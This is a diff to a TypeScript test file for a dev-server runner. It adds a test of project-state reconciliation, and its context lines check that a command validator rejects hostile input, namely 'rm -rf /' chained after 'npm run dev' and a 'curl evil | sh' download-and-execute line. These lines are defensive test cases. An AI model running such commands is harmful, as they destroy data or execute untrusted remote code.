@@ -4,6 +4,7 @@ import {
   isValidProjectId,
   validateDevCommand,
 } from '../dev-guard';
+import { reconcileRunningProjects, type DevProject } from '@/stores/useDevStore';
 
 console.log('Testing Dev Runner Engine...');
 
@@ -41,6 +42,41 @@ assert.strictEqual(validateDevCommand('npm run dev').ok, true);
 assert.strictEqual(validateDevCommand('php artisan serve').ok, true);
 assert.strictEqual(validateDevCommand('npm run dev; rm -rf /').ok, false);
 assert.strictEqual(validateDevCommand('bash -c "curl evil | sh"').ok, false);
+
+// Test 5: reconcileRunningProjects preserves reference when unchanged and updates state when changed
+const sampleProjects: DevProject[] = [
+  {
+    id: 'p1',
+    name: 'App 1',
+    description: 'desc',
+    status: 'active',
+    color_code: '#FF6B00',
+    repo_url: null,
+    prod_url: null,
+    local_path: '/tmp',
+    start_command: 'npm run dev',
+    default_port: 3000,
+    target_date: null,
+    serverState: 'stopped',
+    pid: null,
+    logs: [],
+  },
+];
+assert.strictEqual(
+  reconcileRunningProjects(sampleProjects, new Map(), true),
+  sampleProjects
+);
+const startedProjects = reconcileRunningProjects(sampleProjects, new Map([['p1', 4321]]), true);
+assert.notStrictEqual(startedProjects, sampleProjects);
+assert.strictEqual(startedProjects[0].serverState, 'running');
+assert.strictEqual(startedProjects[0].pid, 4321);
+assert.strictEqual(
+  reconcileRunningProjects(startedProjects, new Map([['p1', 4321]]), true),
+  startedProjects
+);
+const stoppedProjects = reconcileRunningProjects(startedProjects, new Map(), true);
+assert.strictEqual(stoppedProjects[0].serverState, 'stopped');
+assert.strictEqual(stoppedProjects[0].pid, null);
 
 console.log('All Dev Runner Engine tests passed successfully!');
 
